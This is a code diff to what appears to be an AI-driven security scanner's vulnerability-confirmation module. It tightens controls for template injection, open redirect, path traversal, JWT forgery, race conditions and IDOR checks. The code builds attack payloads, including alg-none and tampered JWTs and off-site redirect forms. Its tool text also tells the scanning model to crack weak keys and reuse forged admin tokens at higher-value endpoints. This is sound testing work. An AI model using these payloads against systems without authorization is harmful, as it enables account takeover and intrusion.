@@ -232,6 +232,8 @@ def template_injection(send: Callable[[str], Resp], repeats: int = REPEATS) -> O
             expr = syntax % (a, b)
             hit, ctrl = send(expr), send(expr.replace("*", "x"))
             if product in hit.text and product not in ctrl.text:
+                if product not in send(expr).text:     # must hold again, not on one lucky response
+                    continue
                 return OracleResult("confirmed", "template_expression_evaluated",
                                     f"{expr!r} came back as {product} and its control {expr.replace('*', 'x')!r} did not: the value is evaluated by a template engine")
     return OracleResult("not_confirmed", "template_expression_evaluated", "no arithmetic expression in any of four template syntaxes was evaluated")
@@ -273,21 +275,42 @@ _REDIRECT_FORMS = ["//{host}/x", "https://{host}/x", "https:/{host}/x", "/\\{hos
                    "/https://{host}/x", "https:{host}/x"]
 
 
+def _redirect_host(location: str) -> str | None:
+    """The host a browser would go to for this Location value, or None if it stays on the same site. Browsers treat a
+    backslash as a slash in http(s) URLs and accept "https:/host" and "https:host" for a special scheme, so a server
+    that echoes those forms verbatim does redirect off-site; urlparse() reads them as a path (hostname None), which
+    made 5 of the 9 forms below unable to ever confirm (found 2026-12-07)."""
+    s = location.strip().replace("\\", "/")
+    m = re.match(r"(?i)^(https?):/*", s)
+    if m:
+        rest = s[m.end():]
+    elif s.startswith("//"):
+        rest = s[2:]
+    else:
+        return None
+    host = rest.split("/")[0].split("?")[0].split("#")[0].rsplit("@", 1)[-1].split(":")[0]
+    return host.lower() or None
+
+
+def _is_attacker_host(location: str, host: str) -> bool:
+    got = _redirect_host(location)
+    return got is not None and (got == host or got.endswith("." + host))    # a subdomain of the attacker's host is the attacker's
+
+
 def open_redirect(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
     """`send(value)`. Several forms of a URL on a fresh unreachable host (plain, scheme-relative, backslash, embedded-credential, suffixed), tried in turn since a filter that
     blocks one form may let another through. Confirmed when a response is a redirect (3xx) whose Location header points at that host, and a control (a relative path) does
     not, every time. Redirects are never followed, so the check reads the header the server sent."""
-    from urllib.parse import urlparse
     for _ in range(repeats):
         host = f"{canary()}.example"
         ctrl = send("/secai-local-path")
-        if urlparse((ctrl.headers or {}).get("location", "")).hostname == host:
+        if _is_attacker_host((ctrl.headers or {}).get("location", ""), host):
             return OracleResult("not_confirmed", "redirect_to_attacker_host", "the control also redirected to that host")
         hit_form = None
         for form in _REDIRECT_FORMS:
             hit = send(form.format(host=host))
             loc = (hit.headers or {}).get("location", "")
-            if 300 <= hit.status < 400 and urlparse(loc).hostname == host:
+            if 300 <= hit.status < 400 and _is_attacker_host(loc, host):
                 hit_form = (form, loc)
                 break
         if hit_form is None:
@@ -373,6 +396,12 @@ def path_traversal_known_file(send: Callable[[str], Resp], target_path: str, mar
     `mass_assignment`/`sequential_idor` use, over a path the model supplies instead of a fixed name list."""
     if marker in send("secai-baseline.txt").text:
         return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "the baseline response already holds the marker")
+    # Control (added 2026-12-07): the file named directly, with no traversal. If that already returns the marker, the
+    # file is inside what the endpoint serves anyway, and a server that strips "../" would turn every payload below into
+    # this same request - a marker in its response would prove nothing about leaving the base directory.
+    if marker in send(target_path).text:
+        return OracleResult("not_confirmed", "file_content_outside_the_base_directory",
+                            "the file is returned when named directly, without any traversal: it is not outside what this endpoint serves")
     for depth in _DEPTHS:
         for up in _UP.values():
             ctrl = send(up * depth + f"{canary()}.properties")
@@ -485,7 +514,10 @@ def forged_tokens(token: str) -> list[tuple[str, str]]:
     except (ValueError, json.JSONDecodeError):
         return []
     none_h = _b64e(json.dumps({**header, "alg": "none"}, separators=(",", ":")).encode())
-    bad_sig = parts[2][:-1] + ("A" if parts[2][-1:] != "A" else "B") if parts[2] else "AAAA"
+    # Damage the FIRST character: all 6 of its bits are signature bits. The last character of an HS256/RS256 signature carries
+    # base64 padding bits, so swapping "A" for "B" there decoded to the SAME signature bytes and a correctly verifying server
+    # accepted it - a false "signature not verified" (found reading the code, 2026-12-07).
+    bad_sig = ("B" if parts[2][0] == "A" else "A") + parts[2][1:] if parts[2] else "AAAA"
     changed = _b64e(json.dumps({**payload, "secai": canary()}, separators=(",", ":")).encode())
     return [("alg none, no signature", f"{none_h}.{parts[1]}."), ("damaged signature", f"{parts[0]}.{parts[1]}.{bad_sig}"),
             ("changed payload, old signature", f"{parts[0]}.{changed}.{parts[2]}")]
@@ -655,7 +687,9 @@ def race_condition(attempt: Callable[[], Resp], control: Callable[[], Resp], par
 
     with ThreadPoolExecutor(max_workers=parallel) as pool:
         hits = list(pool.map(lambda _: _attempt_or_rejected(), range(parallel)))
-    succeeded = sum(1 for h in hits if differs(h, c2))
+    # A 5xx or 429 under load also differs from the rejected control, but is not a success: counting it made an
+    # overloaded or rate-limited endpoint look raced (found 2026-12-07). Only a non-error answer counts.
+    succeeded = sum(1 for h in hits if h.status < 400 and differs(h, c2))
     if succeeded >= 2:
         return OracleResult("confirmed", "race_condition_toctou",
                             f"{succeeded} of {parallel} concurrent attempts at a single-use action each came back unlike the rejected control "
@@ -948,7 +982,8 @@ def stored_xss(store: Callable[[str], Resp], read: Callable[[], Resp], repeats: 
                         f"a fresh `<tag>` canary survived unescaped on read-back, {repeats}/{repeats} times: the value is stored and rendered without HTML-encoding")
 
 
-def sequential_idor(read: Callable[[str], Resp], ids: list, repeats: int = 1) -> OracleResult:
+def sequential_idor(read: Callable[[str], Resp], ids: list, repeats: int = 1,
+                    anon_read: Callable[[str], Resp] | None = None) -> OracleResult:
     """`read(id)` re-sends the SAME request (same identity, same session) varying only `id`, for each id in `ids` - ids the hypothesis believes
     belong to OTHER accounts, reached by walking an object-id path segment or parameter the caller never proved it owns. Confirmed when at least
     two different ids both answer 2xx with bodies that genuinely differ from one another (not the same shell, not the same not-found page, not
@@ -983,8 +1018,18 @@ def sequential_idor(read: Callable[[str], Resp], ids: list, repeats: int = 1) ->
         if _all_static() and _pairs_differ(-1):
             continue
         return OracleResult("not_confirmed", "sequential_idor", "every id that did answer reads alike: this does not show distinct private records were read")
+    if anon_read is not None:
+        # Control (added 2026-12-07): records anyone can read without logging in (a product page) are public, not
+        # private - distinct content per id alone confirmed those as IDOR.
+        for i, r in hits:
+            a = anon_read(i)
+            if 200 <= a.status < 300 and a.text and not differs(r, a):
+                return OracleResult("not_confirmed", "sequential_idor",
+                                    f"id {i} answers the same without logging in: these records are public, not another account's private data")
     return OracleResult("confirmed", "sequential_idor",
-                        f"the same session read {len(hits)} of {len(ids)} ids with pairwise-distinct 2xx content: one account can read other accounts' private records")
+                        f"the same session read {len(hits)} of {len(ids)} ids with pairwise-distinct 2xx content"
+                        + (" that an anonymous request does not get" if anon_read is not None else "")
+                        + ": one account can read other accounts' private records")
 
 
 def _pkcs7_pad(data: bytes, block_size: int) -> bytes:
@@ -1216,6 +1261,28 @@ def oracle_tool(http):
                                      "as_form": as_form, "cookie": cookie}))
         return Resp(status, text, {str(k).lower(): str(v) for k, v in (out.get("headers") or {}).items()})
 
+    def _jwt_sender(args: dict, who: str, method: str, path: str, ids: list[str]) -> Callable[[str], Resp]:
+        """How a JWT oracle sends one token: in a header (`header`/`scheme`, default Authorization: Bearer) or, with
+        `cookie_name`, as that cookie next to the identity's other session cookies. A header named Cookie or Host is
+        refused: the transport always sends its own, so such a token never reached the target (found 2026-12-07)."""
+        cookie_name = str(args.get("cookie_name", "")).strip()
+        if cookie_name:
+            validate_header_name(cookie_name)      # a cookie name is an RFC 6265 token, the same charset
+
+            def send(t: str) -> Resp:
+                http._login(who)
+                with http._lock:
+                    jar = dict(http._cookies.get(who, {}))
+                jar[cookie_name] = t
+                return call(who, method, path, {}, ids, cookie=jar)
+            return send
+        header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
+        validate_header_name(header)
+        if header.lower() in ("cookie", "host"):
+            raise ValueError(f"header {header!r} cannot carry the token: the transport always sends its own {header}. "
+                             "For a token kept in a cookie, pass cookie_name (e.g. \"token\") instead of header/scheme")
+        return lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()})
+
     def call_raw(identity: str, method: str, path: str, raw: bytes, content_type: str, ids: list[str]) -> Resp:
         http._login(identity)
         out = http._send(identity, method, path, {}, {}, None, raw=raw, content_type=content_type)
@@ -1269,16 +1336,12 @@ def oracle_tool(http):
             token = str(args.get("token", ""))
             if not token:
                 raise ValueError("jwt_signature_not_verified needs token (a JWT you got from a login response) and path (an endpoint that needs it)")
-            header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
-            validate_header_name(header)
-            res = jwt_signature_not_verified(lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()}), token)
+            res = jwt_signature_not_verified(_jwt_sender(args, who, method, path, ids), token)
         elif kind == "jwt_weak_key_forgery":
             token, claims = str(args.get("token", "")), args.get("claims")
             if not token or not isinstance(claims, dict) or not claims:
                 raise ValueError("jwt_weak_key_forgery needs token (a JWT you got from a login response), path, and claims (a JSON object, e.g. {\"sub\": \"admin\"})")
-            header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
-            validate_header_name(header)
-            res = jwt_weak_key_forgery(lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()}), token, claims)
+            res = jwt_weak_key_forgery(_jwt_sender(args, who, method, path, ids), token, claims)
         elif kind in ("missing_role_check", "csrf_missing"):
             verify_path = str(args.get("verify_path", ""))
             if not verify_path:
@@ -1358,6 +1421,10 @@ def oracle_tool(http):
         elif kind == "host_header_poisoning":
             header_name = str(args.get("header", "X-Forwarded-Host"))
             validate_header_name(header_name)
+            if header_name.lower() in ("host", "cookie"):
+                raise ValueError(f"header {header_name!r} cannot be set: the sandbox transport always sends its own Host (the target "
+                                  "is fixed) and the identity's own Cookie, so the oracle could never confirm through it. Use an "
+                                  "override header such as X-Forwarded-Host, X-Host or X-Original-Host")
             res = host_header_poisoning(lambda host: call(who, method, path, {}, ids, {header_name: host}),
                                         lambda: call(who, method, path, {}, ids))
         elif kind == "mass_assignment":
@@ -1404,6 +1471,8 @@ def oracle_tool(http):
                 raise ValueError("padding_oracle needs cookie_name and cookie_value (the base64 IV+ciphertext value this cookie/token "
                                   "currently holds - read it from a previous response's Set-Cookie, or wherever the target issued it)")
             block_size = int(args.get("block_size") or 16)
+            if block_size not in (8, 16):
+                raise ValueError("block_size must be 8 (DES/3DES) or 16 (AES)")
             tries = max(8, min(int(args.get("tries") or 64), 128))
             body, as_form = args.get("body") or {}, bool(args.get("form"))
             full_decrypt = bool(args.get("full_decrypt"))
@@ -1419,7 +1488,9 @@ def oracle_tool(http):
             if not isinstance(id_list, list) or len(id_list) < 2 or "{id}" not in path:
                 raise ValueError("sequential_idor needs path containing '{id}' and ids (a list of at least two ids the hypothesis "
                                   "believes belong to other accounts)")
-            res = sequential_idor(lambda rid: call(who, method, path.replace("{id}", str(rid)), {}, ids), id_list)
+            res = sequential_idor(lambda rid: call(who, method, path.replace("{id}", str(rid)), {}, ids), id_list,
+                                  anon_read=(None if who == "none" else
+                                             lambda rid: call("none", method, path.replace("{id}", str(rid)), {}, ids)))
         else:
             raise ValueError(f"kind must be one of {list(KINDS)}")
         res.requests = ids
@@ -1454,7 +1525,7 @@ def oracle_tool(http):
                 "file that cannot exist does not; needs path, param, target_path, marker). "
                 "xxe (param takes an XML document and a parser resolves external entities: /etc/passwd content comes back), xpath_injection (like sql_boolean, XPath conditions), "
                 "ssrf (param takes a URL the server fetches: needs port, the target's own port; home_path = its front page), jwt_signature_not_verified (token = a JWT from a login response, "
-                "path = an endpoint that needs it, header/scheme if not Authorization: Bearer). jwt_weak_key_forgery (like jwt_signature_not_verified, but the key IS checked: "
+                "path = an endpoint that needs it, header/scheme if not Authorization: Bearer, or cookie_name if the token lives in a cookie). jwt_weak_key_forgery (like jwt_signature_not_verified, but the key IS checked: "
                 "cracks it against a short list of default/example keys and mints a token with claims changed, e.g. {\"sub\": \"admin\"}, to claim an identity never "
                 "authenticated as; needs token, path, claims; a confirmed result's artifact.forged_token is the real forged JWT string - if this endpoint's own impact is "
                 "unclear, send that exact token yourself via http_request's headers at a DIFFERENT, higher-value endpoint to show the real, connected impact, then set the "
@@ -1474,7 +1545,7 @@ def oracle_tool(http):
                 "sent concurrently; control_body is the SAME kind of request but against a resource already known to be rejected (a used code, a "
                 "depleted balance), sent once, alone, first - confirmed only if 2+ of the concurrent attempts come back unlike that rejection, i.e. "
                 "more than one looks like it succeeded; needs path, method, control_body). "
-                "insecure_deserialization (path/method takes a raw body a parser - pickle.loads, yaml.load, an unserializer - might turn into live objects: sends a harmless "
+                "insecure_deserialization (path/method takes a raw body that Python's pickle.loads might turn into live objects - only pickle is tested, not YAML or other formats: sends a harmless "
                 "gadget object timed against a control gadget of the same shape; confirmed only by a consistent multi-second delay that proves code ran, never by touching "
                 "the target's data; needs path, method; content_type if not application/octet-stream). "
                 "graphql_introspection (path is a GraphQL endpoint: the __schema query is sent as a real request, confirmed only if it returns real "
@@ -1512,7 +1583,7 @@ def oracle_tool(http):
                 "know its plaintext shape from a decrypt. Both cost up to ~128 requests PER BYTE PER BLOCK (256 in the worst case) against "
                 "max_oracle_requests (default 4096, capped 20000) - spent from THIS SCAN's own request budget, not a separate pool: do not reach for "
                 "either unless --max-requests was raised enough to afford it, and never as a default first move). "
-                "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 25 requests.",
+                "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs from about 4 requests (most kinds) to a few hundred (path_traversal tries every depth and encoding; padding_oracle with full_decrypt up to max_oracle_requests).",
                 _schema(kind={"type": "string", "enum": list(KINDS)}, path={"type": "string"}, param={"type": "string", "optional": True},
                         method={"type": "string", "enum": ["GET", "POST", "PUT", "PATCH", "DELETE"], "optional": True}, base_value={"type": "string", "optional": True},
                         identity={"type": "string", "optional": True}, other_identity={"type": "string", "optional": True},
